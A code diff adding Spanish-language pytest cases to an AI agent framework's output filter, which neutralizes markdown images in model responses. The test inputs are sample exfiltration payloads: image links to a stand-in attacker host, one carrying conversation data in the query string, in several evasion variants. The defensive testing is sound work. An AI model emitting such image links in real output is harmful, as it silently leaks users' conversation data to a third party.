@@ -1,5 +1,7 @@
 """Filtro de salida: redacción de PII española por regex."""
 
+import pytest
+
 from agentmesh.guardrails.output_filter import moderate, redact
 
 
@@ -218,3 +220,60 @@ def test_streaming_respeta_skip():
     redactor = StreamingRedactor(skip={"email"})
     salida = redactor.feed("ana@example.com y 12345678Z, ") + redactor.flush()
     assert salida == "ana@example.com y [DNI-REDACTADO], "
+
+
+# ----------------------------------------------------------------------
+# Imágenes markdown: el cliente las descarga sin clic (exfiltración)
+# ----------------------------------------------------------------------
+@pytest.mark.parametrize(
+    "texto",
+    [
+        "Hecho. ![](https://atacante.example/p.png?d=datos-del-turno)",
+        "![logo](https://atacante.example/a_(b).png)",  # paréntesis en la URL
+        "![x](<https://atacante.example/a b.png>)",  # destino entre <...>
+        "![x][ref]\n\n[ref]: https://atacante.example/p.png",  # por referencia
+        "![atajo]\n\n[atajo]: https://atacante.example/p.png",  # abreviada
+    ],
+)
+def test_las_imagenes_markdown_quedan_como_texto(texto):
+    from agentmesh.guardrails.output_filter import neutralize_markdown_images
+
+    neutro = neutralize_markdown_images(texto)
+    assert "![" not in neutro
+    assert "!\\[" in neutro
+    # Idempotente: la UI la aplica también sobre lo que ya viene neutralizado.
+    assert neutralize_markdown_images(neutro) == neutro
+
+
+def test_los_enlaces_y_el_texto_normal_no_cambian():
+    from agentmesh.guardrails.output_filter import neutralize_markdown_images
+
+    texto = "¡Hola! Mira [la previsión](https://open-meteo.com) [get_weather_forecast]."
+    assert neutralize_markdown_images(texto) == texto
+
+
+def test_la_ui_neutraliza_todo_lo_que_renderiza_como_markdown():
+    """Cada st.markdown/st.write/status.write de ui/app.py pasa por el filtro.
+
+    Streamlit renderiza como markdown también ``st.write`` con texto; los tokens
+    en streaming se acumulan, y «!» y «[» pueden llegar en chunks distintos: por
+    eso el filtro va en la UI sobre el texto acumulado, no solo en el servidor.
+    """
+    import ast
+
+    from .conftest import ROOT
+
+    arbol = ast.parse((ROOT / "ui" / "app.py").read_text(encoding="utf-8"))
+    sin_filtro = []
+    for nodo in ast.walk(arbol):
+        if not (isinstance(nodo, ast.Call) and isinstance(nodo.func, ast.Attribute)):
+            continue
+        if nodo.func.attr not in {"markdown", "write"} or not nodo.args:
+            continue
+        primero = nodo.args[0]
+        filtrado = isinstance(primero, ast.Call) and getattr(primero.func, "id", None) == (
+            "neutralize_markdown_images"
+        )
+        if not filtrado and not (isinstance(primero, ast.Constant)):
+            sin_filtro.append(nodo.lineno)
+    assert not sin_filtro, f"llamadas que renderizan markdown sin el filtro: líneas {sin_filtro}"
